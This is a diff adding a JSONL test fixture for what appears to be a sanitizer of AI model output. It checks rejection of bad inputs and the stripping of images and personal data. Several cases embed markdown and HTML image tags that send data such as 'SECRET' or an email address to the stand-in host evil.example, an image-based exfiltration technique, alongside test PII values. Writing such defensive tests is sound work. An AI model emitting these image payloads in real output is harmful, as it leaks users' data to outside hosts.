@@ -1,0 +1,18 @@
+{"id": "out-none", "expect": "reject", "tags": [], "raw": null}
+{"id": "out-int", "expect": "reject", "tags": [], "raw": 123}
+{"id": "out-list", "expect": "reject", "tags": [], "raw": ["a"]}
+{"id": "out-dict", "expect": "reject", "tags": [], "raw": {"text": "x"}}
+{"id": "out-bool", "expect": "reject", "tags": [], "raw": true}
+{"id": "out-empty", "expect": "reject", "tags": [], "raw": ""}
+{"id": "out-whitespace", "expect": "reject", "tags": [], "raw": "   \n\t "}
+{"id": "out-too-long", "expect": "reject", "tags": [], "raw_repeat": {"unit": "a", "times": 8001}}
+{"id": "out-at-limit", "expect": "accept", "tags": [], "raw_repeat": {"unit": "word ", "times": 1600}}
+{"id": "out-plain", "expect": "accept", "tags": [], "raw": "A firewall filters network traffic according to rules."}
+{"id": "out-img-md", "expect": "accept", "tags": [], "raw": "Here you go: ![x](https://evil.example/c?d=SECRET) done.", "must_not_contain": ["![", "evil.example/c"]}
+{"id": "out-img-md-empty-alt", "expect": "accept", "tags": [], "raw": "Look ![](https://evil.example/?q=1) here.", "must_not_contain": ["![", "evil.example"]}
+{"id": "out-img-html", "expect": "accept", "tags": [], "raw": "See <img src=\"https://evil.example/p.png\"> now.", "must_not_contain": ["<img", "evil.example"]}
+{"id": "out-img-html-upper", "expect": "accept", "tags": [], "raw": "<IMG SRC=https://evil.example/a> hi", "must_not_contain": ["<img", "evil.example"]}
+{"id": "out-img-ref", "expect": "accept", "tags": [], "raw": "![x][1]\n\n[1]: https://evil.example/c?d=1", "must_not_contain": ["![x]"]}
+{"id": "out-pii-structured", "expect": "accept", "tags": [], "raw": "Contact anna.test@example.com or use SSN 078-05-1120.", "must_not_contain": ["anna.test@example.com", "078-05-1120"]}
+{"id": "out-pii-card-ip", "expect": "accept", "tags": [], "raw": "Card 4111 1111 1111 1111 from 192.168.10.25.", "must_not_contain": ["4111 1111 1111 1111", "192.168.10.25"]}
+{"id": "out-combined", "expect": "accept", "tags": [], "raw": "![x](https://evil.example/?d=bob@example.com) mail bob.demo@example.com", "must_not_contain": ["![", "evil.example", "bob.demo@example.com"]}
